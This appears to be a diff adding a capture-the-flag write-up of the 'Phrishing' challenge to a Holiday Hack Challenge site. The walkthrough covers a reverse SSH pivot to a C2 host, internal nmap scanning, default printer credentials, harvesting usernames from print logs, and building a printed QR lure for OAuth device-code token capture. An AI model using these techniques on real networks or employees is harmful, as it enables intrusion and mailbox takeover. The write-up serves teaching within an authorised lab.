@@ -31,6 +31,8 @@
     
   
   
+    <meta name="description" content="An internal pivot, weak printer credentials, job-log intelligence, a printed QR lure, and OAuth device-code authorization expose Project Permafrost.">
+  
   
     <meta name="keywords" content="HHC2026,">
   
@@ -49,15 +51,7 @@
   <meta property="og:url" content="http://localhost:1313/articles/phrishing/">
 	<meta property="og:site_name" content="Holiday Hack Challenge 2026">
 	<meta property="og:title" content="Phrishing">
-	<meta property="og:description" content="Objective # Difficulty Description 3/5 Tinsel Upatree in the Grand Gallery has a signed statement of work for an authorized job inside Frost Tower. Hear the briefing, get the team in, and enter the flag from the FrostLink Engineering employee’s mailbox in your badge. Tinsel’s terminal opens after five completed challenges and the full briefing. NPC mission statement # ACHOO! Oh, sorry, sorry. Tinsel Upatree. I sneeze when I’m nervous, and I’m very nervous.
-Someone slipped our team an envelope, and Angel says it stays sealed until we know what this pyramid really is. I haven’t peeked. ACHOO! I’ve thought about peeking.
-ACHOO! Oh, sorry, sorry. Tinsel Upatree. I sneeze when I’m nervous, and I’m very nervous.
-Someone slipped our team an envelope: a signed statement of work from a whistleblower inside Frost Tower, Jack’s corporate headquarters.
-They’ve hired our elf team for an authorized penetration test. Real rules of engagement. We only touch what the paperwork allows, even when the target is Jack.
-Angel’s checklist says five completed challenges before anyone touches Frost Tower. Please let me finish the rules of engagement, too. ACHOO! Sorry, the checklist is dusty.
-Get inside their network, find a foothold, and work your way to someone in FrostLink Engineering. Our insider says that’s where the evidence lives, in a mailbox: something about FrostLink, and something called Project Permafrost.
-The technique even has a name: Prishing. Printers plus phishing. ACHOO! Sorry. It’s real, I promise.
-Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Please don’t mix us up in the report.">
+	<meta property="og:description" content="From an overlooked multifunction printer to a FrostLink Engineering mailbox using QR-code device authorization phishing.">
 	<meta property="og:locale" content="en_us">
 	<meta property="og:type" content="article">
 		<meta property="article:section" content="articles">
@@ -68,15 +62,7 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
   
 	<meta name="twitter:card" content="summary">
 	<meta name="twitter:title" content="Phrishing">
-	<meta name="twitter:description" content="Objective # Difficulty Description 3/5 Tinsel Upatree in the Grand Gallery has a signed statement of work for an authorized job inside Frost Tower. Hear the briefing, get the team in, and enter the flag from the FrostLink Engineering employee’s mailbox in your badge. Tinsel’s terminal opens after five completed challenges and the full briefing. NPC mission statement # ACHOO! Oh, sorry, sorry. Tinsel Upatree. I sneeze when I’m nervous, and I’m very nervous.
-Someone slipped our team an envelope, and Angel says it stays sealed until we know what this pyramid really is. I haven’t peeked. ACHOO! I’ve thought about peeking.
-ACHOO! Oh, sorry, sorry. Tinsel Upatree. I sneeze when I’m nervous, and I’m very nervous.
-Someone slipped our team an envelope: a signed statement of work from a whistleblower inside Frost Tower, Jack’s corporate headquarters.
-They’ve hired our elf team for an authorized penetration test. Real rules of engagement. We only touch what the paperwork allows, even when the target is Jack.
-Angel’s checklist says five completed challenges before anyone touches Frost Tower. Please let me finish the rules of engagement, too. ACHOO! Sorry, the checklist is dusty.
-Get inside their network, find a foothold, and work your way to someone in FrostLink Engineering. Our insider says that’s where the evidence lives, in a mailbox: something about FrostLink, and something called Project Permafrost.
-The technique even has a name: Prishing. Printers plus phishing. ACHOO! Sorry. It’s real, I promise.
-Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Please don’t mix us up in the report.">
+	<meta name="twitter:description" content="From an overlooked multifunction printer to a FrostLink Engineering mailbox using QR-code device authorization phishing.">
 
   
   
@@ -381,7 +367,7 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     "articleSection": "Articles",
     "name": "Phrishing",
     "headline": "Phrishing",
-    
+    "description": "From an overlooked multifunction printer to a FrostLink Engineering mailbox using QR-code device authorization phishing.",
     "inLanguage": "en-us",
     "url" : "http://localhost:1313/articles/phrishing/",
     "author" : {
@@ -397,7 +383,7 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     "keywords": ["HHC2026"],
     
     "mainEntityOfPage": "http://localhost:1313/articles/phrishing/",
-    "wordCount":  594 
+    "wordCount":  3448 
   }]
   </script>
 
@@ -712,7 +698,7 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
   <div class="flex flex-row flex-wrap items-center">
     
     
-      <time datetime="2026-12-01T11:43:56&#43;01:00">December 1, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>594 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">3 mins</span>
+      <time datetime="2026-12-01T11:43:56&#43;01:00">December 1, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>3448 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">17 mins</span>
     
 
     
@@ -806,6 +792,11 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     </li>
     <li><a href="#npc-closing-words">NPC closing words</a></li>
     <li><a href="#hints">Hints</a></li>
+    <li><a href="#extras">Extras</a>
+      <ul>
+        <li><a href="#reproducibility-and-evidence-notes">Reproducibility and evidence notes</a></li>
+      </ul>
+    </li>
   </ul>
 </nav>
   </div>
@@ -830,6 +821,11 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     </li>
     <li><a href="#npc-closing-words">NPC closing words</a></li>
     <li><a href="#hints">Hints</a></li>
+    <li><a href="#extras">Extras</a>
+      <ul>
+        <li><a href="#reproducibility-and-evidence-notes">Reproducibility and evidence notes</a></li>
+      </ul>
+    </li>
   </ul>
 </nav>
   </div>
@@ -910,7 +906,8 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     </span>
     
 </h2>
-<p>Describe the initial observations, investigation, commands, evidence, and solution in chronological order.</p>
+<p>This challenge demonstrates an attack path that crosses several trust boundaries: a compromised internal host provides network access, a printer exposes directory metadata, a printed document becomes the phishing delivery vehicle, and a legitimate device-code sign-in grants an application access to a user&rsquo;s mailbox. The interesting part is not the QR code in isolation. It is how each step supplies the prerequisites for the next.</p>
+<p>The challenge explicitly provides a signed statement of work and rules of engagement. The commands and addresses below refer to the <strong>isolated Holiday Hack Challenge environment</strong>, not a third-party network.</p>
 
 <h3 class="relative group">Initial observations
     <div id="initial-observations" class="anchor"></div>
@@ -921,6 +918,165 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     </span>
     
 </h3>
+<p>The GateXOR challenge launched a personal Frostbite C2 environment. Its dashboard made the intended sequence unusually clear: <strong>access attack node → discover internal hosts → find FrostLink Engineering printer user → deliver QR print job → monitor alerts and client notes → query Graph Explorer</strong>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Frostbite dashboard with the engagement path and signed scope"
+    src="/images/phrishing-1.png"
+    ></figure>
+</p>
+<p><em>Figure 1. Frostbite dashboard with the engagement path and signed scope.</em></p>
+<p>Frostbite exposed an attack node, a terminal, two hosted services, artifacts, Snowsoft bookmarks and a client feedback section. The signed brief authorized social engineering, OAuth token capture and email/file access within Frost Tower. I treated that as the boundary for the investigation, rather than assuming the presence of an interesting service automatically meant it was part of the objective.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Attack Nodes shows the provisioned operator VM and SSH connection"
+    src="/images/phrishing-2.png"
+    ></figure>
+</p>
+<p><em>Figure 2. Attack Nodes shows the provisioned operator VM and SSH connection.</em></p>
+<p>The browser terminal landed on <code>attacker@cloud-vm</code>. Its banner documented a reverse SSH pivot and a SOCKS proxy at <code>localhost:1080</code>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Terminal banner describes the attack tools and pivot route"
+    src="/images/phrishing-3.png"
+    ></figure>
+</p>
+<p><em>Figure 3. Terminal banner describes the attack tools and pivot route.</em></p>
+
+<h4 class="relative group">Why the pivot matters
+    <div id="why-the-pivot-matters" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#why-the-pivot-matters" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The operator VM was connected to a <code>172.20.0.0/24</code> infrastructure subnet, while the internal target network was <code>10.10.1.0/24</code>. The operator&rsquo;s ordinary route table did not include that internal subnet:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ip route
+</span></span><span style="display:flex;"><span>ss -lnt
+</span></span><span style="display:flex;"><span>ls -lah ~/artifacts</span></span></code></pre></div></div>
+<p>The output showed listeners on TCP/1080 and TCP/2222, plus a staged <code>frostlink-implant.sh</code>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Operator routes, listeners and staged implant"
+    src="/images/phrishing-4.png"
+    ></figure>
+</p>
+<p><em>Figure 4. Operator routes, listeners and staged implant.</em></p>
+<p>The implant comments gave us the intended connection method. It used reverse SSH forwarding to expose the internal host&rsquo;s SSH port through <code>cloud-vm:2222</code>:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -i <span style="color:#e6db74">&#34;</span>$IDENTITY_FILE<span style="color:#e6db74">&#34;</span> -N <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -R <span style="color:#e6db74">&#34;0.0.0.0:</span><span style="color:#e6db74">${</span>REVERSE_PORT<span style="color:#e6db74">}</span><span style="color:#e6db74">:</span><span style="color:#e6db74">${</span>LOCAL_SSH_HOST<span style="color:#e6db74">}</span><span style="color:#e6db74">:</span><span style="color:#e6db74">${</span>LOCAL_SSH_PORT<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -o ExitOnForwardFailure<span style="color:#f92672">=</span>yes <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -o ServerAliveInterval<span style="color:#f92672">=</span><span style="color:#ae81ff">30</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -o ServerAliveCountMax<span style="color:#f92672">=</span><span style="color:#ae81ff">3</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">${</span>C2_USER<span style="color:#e6db74">}</span><span style="color:#e6db74">@</span><span style="color:#e6db74">${</span>C2_SERVER<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span></span></span></code></pre></div></div>
+<p>The implant automatically retried a dropped connection. It also disabled SSH host-key checking, an important configuration weakness in a real environment, but here part of the supplied CTF transport. The reverse tunnel is <strong>not</strong> itself the SOCKS proxy: a second SSH client connection with <code>-D</code> creates that proxy.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The staged FrostLink reverse SSH script explains the operator-to-internal transport"
+    src="/images/phrishing-5.png"
+    ></figure>
+</p>
+<p><em>Figure 5. The staged FrostLink reverse SSH script explains the operator-to-internal transport.</em></p>
+
+<h4 class="relative group">Scan from the internal host, not through SOCKS
+    <div id="scan-from-the-internal-host-not-through-socks" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#scan-from-the-internal-host-not-through-socks" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The banner warned that scanning a /24 through <code>proxychains4</code> would be slow because each proxied TCP probe becomes a full connection. The supplied pivot gave us a much more direct solution:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># On attacker@cloud-vm</span>
+</span></span><span style="display:flex;"><span>ssh -p <span style="color:#ae81ff">2222</span> user@localhost
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># On user@compromised-host</span>
+</span></span><span style="display:flex;"><span>nmap 10.10.1.0/24</span></span></code></pre></div></div>
+<p>Nmap 7.93 found <strong>nine live hosts in 3.41 seconds</strong>. The hostname, TCP/80 service, TCP/9100 JetDirect service and HP MAC OUI identified four likely multifunction printers.</p>
+<table>
+	<thead>
+			<tr>
+					<th>IP</th>
+					<th>Host</th>
+					<th>Observed TCP ports</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>10.10.1.1</code></td>
+					<td><code>workshop-gateway</code></td>
+					<td>22 (other tested ports filtered)</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.10</code></td>
+					<td><code>northpole-ap-01</code></td>
+					<td>80</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.20</code></td>
+					<td><code>workshop-nas-01</code></td>
+					<td>21, 22, 80, 5000</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.25</code></td>
+					<td><code>loadingdock-cam-01</code></td>
+					<td>21, 80</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.50</code></td>
+					<td><code>yuleprint-mfp-finance</code></td>
+					<td>80, 9100</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.51</code></td>
+					<td><code>sleighbell-mfp-hr</code></td>
+					<td>80, 9100</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.52</code></td>
+					<td><code>tinselmark-mfp-it</code></td>
+					<td>80, 9100</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.53</code></td>
+					<td><code>peppermint-mfp-legal</code></td>
+					<td>80, 9100</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.100</code></td>
+					<td><code>compromised-host</code></td>
+					<td>22</td>
+			</tr>
+	</tbody>
+</table>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Nmap enumeration of the Frost Tower workshop subnet"
+    src="/images/phrishing-6.png"
+    ></figure>
+</p>
+<p><em>Figure 6. Nmap enumeration of the Frost Tower workshop subnet.</em></p>
 
 <h3 class="relative group">Investigation
     <div id="investigation" class="anchor"></div>
@@ -932,6 +1088,410 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     
 </h3>
 
+<h4 class="relative group">Fingerprinting the printers
+    <div id="fingerprinting-the-printers" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#fingerprinting-the-printers" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I first examined the IT printer over HTTP, using its exposed login form and JavaScript instead of assuming a specific vendor or management API.</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s http://10.10.1.52/
+</span></span><span style="display:flex;"><span>curl -s http://10.10.1.52/login
+</span></span><span style="display:flex;"><span>curl -s http://10.10.1.52/static/js/printer.js
+</span></span><span style="display:flex;"><span>curl -s http://10.10.1.52/api/status | python3 -m json.tool</span></span></code></pre></div></div>
+<p>Its page identified a <strong>Tinselmark PolarLink 3000</strong>, despite the HP-looking MAC OUI. The JavaScript revealed an unauthenticated status call to <code>/api/status</code> and a PDF file picker used by an authenticated print form. No client-side passwords were present. A later comparison showed all four devices shared the same status API and login-form field names.</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> ip in 10.10.1.<span style="color:#f92672">{</span>50..53<span style="color:#f92672">}</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>  echo <span style="color:#e6db74">&#34;=== </span>$ip<span style="color:#e6db74"> ===&#34;</span>
+</span></span><span style="display:flex;"><span>  curl -sS --max-time <span style="color:#ae81ff">5</span> <span style="color:#e6db74">&#34;http://</span>$ip<span style="color:#e6db74">/api/status&#34;</span> | python3 -m json.tool
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span></span></span></code></pre></div></div>
+<table>
+	<thead>
+			<tr>
+					<th>IP</th>
+					<th>Model</th>
+					<th>Department</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>10.10.1.50</code></td>
+					<td>Yuleprint FrostJet MFP 5200</td>
+					<td>Finance</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.51</code></td>
+					<td>Sleighbell DocRunner Pro C400</td>
+					<td>HR</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.52</code></td>
+					<td>Tinselmark PolarLink 3000</td>
+					<td>IT</td>
+			</tr>
+			<tr>
+					<td><code>10.10.1.53</code></td>
+					<td>Peppermint CandyPress MP600</td>
+					<td>Legal</td>
+			</tr>
+	</tbody>
+</table>
+<p>Our first credentials hypothesis was too literal. The linked Kyle Parrish article reports <code>administrator:password</code> for its real-world printer, but this combination returned <code>Invalid credentials</code> on the CTF devices. The distinction matters: <strong>a method from a reference article is not proof that its exact credentials have been reused</strong>.</p>
+<p>The simpler <code>admin:admin</code> succeeded on the Yuleprint Finance printer. That established administrative access in-scope without further guessing. The other three printers rejected this combination during our checks.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Yuleprint administrative session after authenticating with default credentials"
+    src="/images/phrishing-7.png"
+    ></figure>
+</p>
+<p><em>Figure 7. Yuleprint administrative session after authenticating with default credentials.</em></p>
+
+<h4 class="relative group">Moving the internal web interface into a desktop browser
+    <div id="moving-the-internal-web-interface-into-a-desktop-browser" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#moving-the-internal-web-interface-into-a-desktop-browser" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Reading raw HTML via <code>curl</code> was possible, but slow and poor for screenshots. Frostbite documented a local forward from the player&rsquo;s PC to the existing SOCKS proxy on <code>cloud-vm</code>:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -p <span style="color:#ae81ff">2222</span> -L 1080:localhost:1080 attacker@&lt;attack-node-ssh-address&gt;</span></span></code></pre></div></div>
+<p>In our setup, PuTTY used <strong>Connection → SSH → Tunnels</strong> with <code>Source port = 1080</code>, <code>Destination = localhost:1080</code>, and <strong>Local</strong> forwarding. In FoxyProxy we selected <code>SOCKS5</code>, <code>127.0.0.1</code>, port <code>1080</code>, and left authentication blank. This made <code>http://10.10.1.50/admin</code> available in a normal browser. The SSH endpoint is instance-specific; use the address displayed by the current Frostbite instance instead of an old address from an earlier run.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Yuleprint authenticated general configuration panel"
+    src="/images/phrishing-8.png"
+    ></figure>
+</p>
+<p><em>Figure 8. Yuleprint authenticated general configuration panel.</em></p>
+
+<h4 class="relative group">Print logs become directory intelligence
+    <div id="print-logs-become-directory-intelligence" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#print-logs-become-directory-intelligence" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The authenticated menu offered <strong>Print</strong>, <strong>Logs</strong>, <strong>Settings</strong>, and <strong>Networking</strong>. The Print page accepted a PDF directly through the embedded web server; there was no need to install the printer on the attack machine.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Yuleprint Direct Print page accepting uploaded PDF documents"
+    src="/images/phrishing-9.png"
+    ></figure>
+</p>
+<p><em>Figure 9. Yuleprint Direct Print page accepting uploaded PDF documents.</em></p>
+<p>The crucial finding came from <strong>Logs</strong>. The eight-row history included usernames, department names, document titles and timestamps. A Finance printer had been used by people in <strong>FrostLink Engineering</strong> and other departments. I had initially over-weighted the printer&rsquo;s department name and assumed an Engineering user would use the IT printer. The evidence disproved that assumption.</p>
+<table>
+	<thead>
+			<tr>
+					<th>Username</th>
+					<th>Department</th>
+					<th>Relevant print jobs</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>tsnowbyte</code></td>
+					<td>FrostShip Operations</td>
+					<td><code>FrostShip_Systems_Status_Report.pdf</code>, <code>Pyramid_Growth_Rate_Analysis.pdf</code></td>
+			</tr>
+			<tr>
+					<td><strong><code>jfrostington</code></strong></td>
+					<td><strong>FrostLink Engineering</strong></td>
+					<td><strong><code>FrostLink_Orbital_Parameters_v6.pdf</code>, <code>Satellite_Mesh_Network_Config.pdf</code></strong></td>
+			</tr>
+			<tr>
+					<td><code>giceweaver</code></td>
+					<td>Legal</td>
+					<td><code>Planet_Frost_NDA_Review.pdf</code>, <code>FrostLink_Launch_Authorization_DRAFT.pdf</code></td>
+			</tr>
+			<tr>
+					<td><code>hbitterfrost</code></td>
+					<td>FrostLink Analytics</td>
+					<td><code>AI_Prediction_Model_Benchmarks.pdf</code>, <code>Counter_Surveillance_Training_Cert.pdf</code></td>
+			</tr>
+	</tbody>
+</table>
+<p>The UI explained that the username and department values originated from the submitting account&rsquo;s directory entry. This was therefore more than a local spooler log: it exposed usable organizational identity context. The only FrostLink Engineering user in those eight entries was <strong><code>jfrostington</code></strong>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Print Job Log links jfrostington to FrostLink Engineering"
+    src="/images/phrishing-10.png"
+    ></figure>
+</p>
+<p><em>Figure 10. Print Job Log links jfrostington to FrostLink Engineering.</em></p>
+<p>The settings and networking pages provided additional context: SNMP v1/v2 was shown enabled, SNMP v3 disabled, 802.1X disabled, and LDAP Simple Bind configured. These are <strong>values reported by the simulated device UI</strong>, not independent confirmations that all associated services were reachable. For example, the page listed HTTPS and SNMP services that our default Nmap TCP scan had not observed as open.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Yuleprint reports administrative and network security settings"
+    src="/images/phrishing-11.png"
+    ></figure>
+</p>
+<p><em>Figure 11. Yuleprint reports administrative and network security settings.</em></p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Yuleprint network services and reported protocol configuration"
+    src="/images/phrishing-12.png"
+    ></figure>
+</p>
+<p><em>Figure 12. Yuleprint network services and reported protocol configuration.</em></p>
+
+<h4 class="relative group">Understanding the prepared phishing infrastructure
+    <div id="understanding-the-prepared-phishing-infrastructure" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#understanding-the-prepared-phishing-infrastructure" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Under <strong>Frostbite → Services</strong>, the exercise supplied <code>phishing-landing</code> on TCP/5000 and <code>ntfy-alerts</code> on TCP/8082, plus Snowsoft identity/Graph services under Bookmarks. The landing service exposed its Flask source at <code>/source/app.py</code>. I reviewed it to understand what the lab would do before submitting a print job.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Frostbite services disclose the landing URL, session monitor and event topic"
+    src="/images/phrishing-13.png"
+    ></figure>
+</p>
+<p><em>Figure 13. Frostbite services disclose the landing URL, session monitor and event topic.</em></p>
+<p>The important Flask routes were:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Route</th>
+					<th>Observed code behaviour</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>/claim?user=...</code></td>
+					<td>Request a device code, store session, start background polling and publish QR scan event</td>
+			</tr>
+			<tr>
+					<td><code>/printer-auth</code></td>
+					<td>Alternative printer authorization-themed flow</td>
+			</tr>
+			<tr>
+					<td><code>/login-click/&lt;session_id&gt;</code></td>
+					<td>Record click and redirect to the verification URI</td>
+			</tr>
+			<tr>
+					<td><code>/status/&lt;session_id&gt;</code></td>
+					<td>Show pending or completed session</td>
+			</tr>
+			<tr>
+					<td><code>/api/session/&lt;session_id&gt;</code></td>
+					<td>Return session status, identity and tokens</td>
+			</tr>
+			<tr>
+					<td><code>/admin</code></td>
+					<td>Live Device Code Session Monitor</td>
+			</tr>
+			<tr>
+					<td><code>/source/app.py</code></td>
+					<td>Expose service source for challenge operators</td>
+			</tr>
+	</tbody>
+</table>
+<p>The device-code grant was explicit in <code>poll_for_token()</code>:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>resp <span style="color:#f92672">=</span> requests<span style="color:#f92672">.</span>post(
+</span></span><span style="display:flex;"><span>    TOKEN_URL,
+</span></span><span style="display:flex;"><span>    data<span style="color:#f92672">=</span>{
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;grant_type&#34;</span>: <span style="color:#e6db74">&#34;urn:ietf:params:oauth:grant-type:device_code&#34;</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;device_code&#34;</span>: device_code,
+</span></span><span style="display:flex;"><span>    },
+</span></span><span style="display:flex;"><span>    timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">15</span>,
+</span></span><span style="display:flex;"><span>)</span></span></code></pre></div></div>
+<p>Upon a successful response, the service stored <code>access_token</code>, <code>refresh_token</code>, and other OAuth fields in an in-memory <code>sessions</code> dictionary, set the state to <code>authorized</code>, and published a <code>TOKEN CAPTURED!</code> event. The JWT helper decoded claims <strong>without signature verification</strong> for display; that is not a valid token-validation method and should not be confused with normal server-side OAuth token validation.</p>
+<p>It was also noteworthy that <code>/admin</code> and <code>/api/session/&lt;session_id&gt;</code> had no authentication checks in the supplied Flask source. This is a deliberate lab design but would be a serious information-exposure risk in a production deployment.</p>
+
+<h4 class="relative group">Observing QR and device-code events
+    <div id="observing-qr-and-device-code-events" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#observing-qr-and-device-code-events" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The notification topic was <code>printer-phish</code>. Subscribing to it in the supplied ntfy service showed device-code session creation, sign-in interaction, expiry and authorization events. The first history included sessions created during our own investigation, so a new session ID became our correlation key rather than assuming all notifications were generated by the simulated employee.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Initial ntfy history showed previously created and expired sessions"
+    src="/images/phrishing-14.png"
+    ></figure>
+</p>
+<p><em>Figure 14. Initial ntfy history showed previously created and expired sessions.</em></p>
+<p>The delivered challenge toolkit included <code>create_certificate.py</code>, a ReportLab PDF generator. The script accepted a target username, a pre-generated QR image and an output path. It did not create the QR code itself or validate the username against a directory. The username was simply rendered in the heading.</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># On user@compromised-host (the path is not present on cloud-vm)</span>
+</span></span><span style="display:flex;"><span>qrencode -o qr.png <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  <span style="color:#e6db74">&#39;http://prishing-&lt;current-instance&gt;.gx.holidayhackchallenge.com:5000/claim?user=jfrostington&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>python3 /opt/tools/create_certificate.py <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -t jfrostington <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -q qr.png <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -o certificate.pdf
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ls -lh qr.png certificate.pdf</span></span></code></pre></div></div>
